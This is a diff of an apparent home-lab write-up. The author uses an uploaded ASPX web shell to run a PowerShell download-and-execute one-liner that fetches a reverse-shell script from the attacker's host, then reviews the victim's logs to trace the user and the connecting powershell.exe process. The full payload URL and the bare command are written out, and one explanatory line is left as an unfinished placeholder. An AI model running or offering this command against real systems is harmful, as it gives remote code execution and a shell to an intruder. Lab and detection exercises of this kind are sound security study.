@@ -102,4 +102,35 @@ I started a listener on the attacker machine (Kali) and retrieved the reverse sh
 
 Then, I used my `shell.aspx` to retrieve the `revshell.ps1` using the following line in the URL:
 
-http://10.2.10.22/upload/shell.aspx?cmd=powershell.exe%20-exec%20Bypass%20-noexit%20-C%20%22IEX%20(New-Object%20Net.WebClient).DownloadString(%27http://10.2.10.116/revshell.ps1%27)%22
+`http: //10.2.10.22/upload/shell.aspx?cmd=powershell.exe%20-exec%20Bypass%20-noexit%20-C%20%22IEX%20(New-Object%20Net.WebClient).DownloadString(%27http://10.2.10.116/revshell.ps1%27)%22`
+
+The command used without the URL syntax is the following:
+
+powershell.exe -exec Bypass -noexit -C "IEX (New-Object Net.WebClient).DownloadString('http://192.168.56.50/revshell.ps1')"
+
+This command ------------------------------------------.
+
+Running the URL gave me a shell on my Kali VM!
+
+<img width="654" height="196" alt="image" src="https://github.com/user-attachments/assets/05d9c829-0a69-4236-bc0e-a0275defe6fc" />
+
+Through this shell, I ran several commands:
+
+<img width="659" height="462" alt="image" src="https://github.com/user-attachments/assets/3b51c807-a13a-4eff-a2f5-577a2b904c1f" />
+
+Now, to the victim to check the logs!
+
+I was able to find the user who initiated the initial PowerShell script:
+
+<img width="758" height="496" alt="image" src="https://github.com/user-attachments/assets/55e85915-c439-4ba6-99a2-bbb663b36570" />
+
+Then, I was able to find the process who opened the network connection to port 8080, `powershell.exe`:
+
+<img width="623" height="488" alt="image" src="https://github.com/user-attachments/assets/b525ed49-68ea-4786-8a3a-67d292b24161" />
+
+
+
+
+## Reflection
+
+<img width="1217" height="374" alt="image" src="https://github.com/user-attachments/assets/c08a1da1-e594-4c50-baa4-a8a149ba5ddd" />
